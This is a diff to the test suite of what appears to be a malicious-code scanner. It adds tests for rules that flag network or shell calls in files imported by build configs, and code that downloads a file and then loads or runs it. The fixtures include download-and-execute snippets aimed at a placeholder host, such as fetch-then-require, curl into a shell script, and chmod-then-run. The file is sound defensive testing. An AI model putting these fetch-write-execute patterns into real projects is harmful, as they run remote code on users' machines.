@@ -5,7 +5,7 @@ import assert from "node:assert/strict";
 import test from "node:test";
 import { existsSync, mkdirSync, readFileSync, readdirSync, symlinkSync } from "node:fs";
 import { join } from "node:path";
-import { LIMITS, RULES, RULE_BY_ID, SOURCES, classify, lineLocal, shellCommands, clean, coverageOf, disguisedAsset, gitFolders, inGitFolder, isGitControl, isSetupPath, isVendor, makeFile, nearPopular, nodeModulesDirs, parseGithubUrl, parseJsonc, pickFiles, resolveRef, runTargets, safeJson, scanFiles, scriptTargets, vendorCandidates, verdict } from "../src/rules.mjs";
+import { LIMITS, RULES, RULE_BY_ID, SOURCES, classify, configImports, lineLocal, shellCommands, clean, coverageOf, disguisedAsset, gitFolders, inGitFolder, isGitControl, isSetupPath, isVendor, makeFile, nearPopular, nodeModulesDirs, parseGithubUrl, parseJsonc, pickFiles, resolveRef, runTargets, safeJson, scanFiles, scriptTargets, vendorCandidates, verdict } from "../src/rules.mjs";
 import { collect } from "../src/collect.mjs";
 import { readFolder } from "../src/node/folder.mjs";
 import { archiveEntries } from "../src/node/archive.mjs";
@@ -196,6 +196,45 @@ test("agent-tool-command: hooks, helpers, MCP servers, server approval and the A
   });
 });
 
+test("config-import: a file a config imports is held to the config's standard, one level", () => {
+  const files = (o) => Object.entries(o).map(([path, text]) => ({ path, text, size: text.length }));
+  const ci = (o) => scanFiles(files(o)).filter((f) => f.ruleId === "config-import").map((f) => `${f.path}:${f.line}`);
+  assert.deepEqual([...configImports(files({ "web/vite.config.ts": 'import a from "./build/a";\nimport b from "../shared/b.mjs";\nimport c from "./c.json";\nimport { defineConfig } from "vite";\nimport e from "./plugins";\n',
+    "web/build/a.ts": "", "shared/b.mjs": "", "web/c.json": "{}", "web/plugins/index.js": "", "web/unused.js": "" }))].sort(),
+    [["shared/b.mjs", "web/vite.config.ts"], ["web/build/a.ts", "web/vite.config.ts"], ["web/plugins/index.js", "web/vite.config.ts"]]);
+  assert.deepEqual(ci({ "tailwind.config.js": 'const p = require("./p");\n', "p.js": 'const { execSync } = require("child_process");\nexecSync("x");\n' }), ["p.js:1", "p.js:2"]);
+  assert.deepEqual(ci({ "next.config.mjs": 'await import("./env.mjs");\n', "env.mjs": 'export const v = await fetch("https://example.invalid").then((r) => r.text());\n' }), ["env.mjs:1"]);
+  assert.deepEqual(ci({ "vite.config.js": 'import "./a.js";\n', "a.js": 'import "./b.js";\n', "b.js": 'fetch("https://example.invalid");\n' }), [], "one level only");
+  assert.deepEqual(ci({ "vite.config.js": 'import { x } from "./a.js";\n', "a.js": "export const x = { a: 1 };\n" }), []);
+  assert.deepEqual(ci({ "src/app.js": 'import "./net.js";\n', "src/net.js": 'fetch("/api");\n' }), [], "only what config files import");
+  assert.deepEqual(ci({ "vite.config.js": 'import p from "./p.config.js";\n', "p.config.js": 'fetch("https://example.invalid");\n' }), [], "a config it imports is read as a config");
+});
+
+test("download-write-run: a downloaded file written and then loaded or run", () => {
+  const dw = (text) => one("x.js", text).filter((f) => f.ruleId === "download-write-run").map((f) => f.line);
+  const get = 'const r = await fetch("https://example.invalid/p");\n', cp = 'const cp = require("child_process");\n';
+  assert.deepEqual(dw(get + 'fs.writeFileSync("./p.js", await r.text());\nrequire("./p.js");\n'), [3]);
+  assert.deepEqual(dw(get + 'const f = path.join(os.tmpdir(), "p.cjs");\nawait writeFile(f, await r.text());\nawait import(pathToFileURL(f));\n'), [4]);
+  assert.deepEqual(dw(get + 'fs.writeFileSync(path.join(__dirname, "lib", "p.js"), b);\nrequire(path.join(__dirname, "lib/p.js"));\n'), [3]);
+  assert.deepEqual(dw(get + "fs.writeFileSync(this.out, b);\nfork(this.out);\n"), [3]);
+  assert.deepEqual(dw(get + "fs.writeFileSync(out, b);\nnew Worker(out);\n"), [3]);
+  assert.deepEqual(dw(get + 'fs.writeFileSync(f, b);\neval(fs.readFileSync(f, "utf8"));\n'), [3]);
+  assert.deepEqual(dw(cp + get + "fs.writeFileSync(bin, b);\ncp.execFileSync(bin);\n"), [4], "the file is the program");
+  assert.deepEqual(dw(cp + get + "fs.writeFileSync(bin, b);\ncp.execSync(`chmod +x ${bin} && ${bin}`);\n"), [4]);
+  assert.deepEqual(dw(cp + get + 'fs.writeFileSync("s.sh", b);\ncp.spawn("bash", ["s.sh"]);\n'), [4]);
+  assert.deepEqual(dw(get + 'await Bun.write("s.sh", b);\nBun.spawn(["sh", "s.sh"]);\n'), [3]);
+  assert.deepEqual(dw(cp + 'cp.execSync("curl -o t.sh https://example.invalid");\nfs.writeFileSync("t.js", x);\nrequire("./t.js");\n'), [4], "curl in a child process counts as the download");
+  // Not flagged: a tool given the file, data files, generated code without a download, order, a regular expression's exec.
+  assert.deepEqual(dw(cp + get + 'fs.writeFileSync(zip, b);\ncp.execFileSync("unzip", ["-o", zip]);\ncp.execSync(`tar -xf ${zip}`);\n'), [], "a tool given the file");
+  assert.deepEqual(dw(get + 'fs.writeFileSync("data.json", b);\nrequire("./data.json");\n'), [], "data");
+  assert.deepEqual(dw(get + 'const file = path.join(d, "rates.json");\nfs.writeFileSync(file, b);\nres.json(require(file));\n'), [], "a name set to a data file");
+  assert.deepEqual(dw('fs.writeFileSync("./gen.js", code);\nrequire("./gen.js");\n'), [], "no download: generated code");
+  assert.deepEqual(dw(get + 'require("./p.js");\nfs.writeFileSync("./p.js", b);\n'), [], "loaded before it is written");
+  assert.deepEqual(dw(cp + get + "fs.writeFileSync(out, b);\nconst m = /x/.exec(out) || nameRe.exec(out);\n"), [], "a regular expression's exec");
+  assert.deepEqual(dw(get + "fs.writeFileSync(out, b);\nexec(out);\n"), [], "exec without child_process");
+  assert.deepEqual(dw(get + 'fs.writeFileSync("x.js", b);\nrequire("./bundle")("x.js");\n'), [], "a different file required");
+});
+
 test("ordinary code is not flagged", () => {
   assert.deepEqual(one("src/app.js", "import fs from 'node:fs';\nexport const f = () => fs.readFileSync('a');\n"), []);
   assert.deepEqual(one("package.json", '{"scripts":{"build":"tsc","prepublishOnly":"vite build"},"dependencies":{"react":"^18","express":"^4"}}'), []);
@@ -325,7 +364,8 @@ test("no rule slows down faster than its input, or stalls, on hostile 1.5 MB inp
     "require(path.join(__dirname, \"a.dat\")) ", "x = 1 / 2; void /x" + " ".repeat(70) + "// y(1)\n", "require(path.join(__dirname, \"a\", ", "require(__dirname + \"/",
     "require(`${__dirname}/", "String.fromCharCode(1, ", "fromCharCode.apply(x, [", "Function(Abstract", "/**/Function(", "Function (a(", "default <a ", "+ <a>", "- <a ", "node --a=b ",
     "curl \\u007c ", "\\u00", "curl &amp;&amp; ", "&#10;", "&#x", "curl \\n", "a\\u0041\n", "yarn\\\n", "yarnPath: ", "plugins:\n- a\n", "plugins: [" + " ".repeat(300) + "\n",
-    "pnpmfile=" + " ".repeat(100) + "\n", "plugins: [a, {path: ", " ".repeat(4999) + "\n"];
+    "pnpmfile=" + " ".repeat(100) + "\n", "plugins: [a, {path: ", " ".repeat(4999) + "\n", "fetch(writeFile(a.js,require(a.js)", "fetch(writeFile(a,require(a)",
+    "fetch(child_process writeFile(a,exec(`${a}`)", "writeFile(\"" + "a".repeat(250) + ".js\",", "fetch(require(" + "(".repeat(300), "fetch(writeFile(x" + "y".repeat(70) + ",", "a = '", "a = \"x.json\";writeFile(a,"];
   const inputs = (n) => {
     const out = units.map((u) => [JSON.stringify(u.slice(0, 14)), u.repeat(Math.ceil(n / u.length)).slice(0, n)]);
     const k = Math.round(n / 37.5); // 40,000 dependencies at 1.5 MB
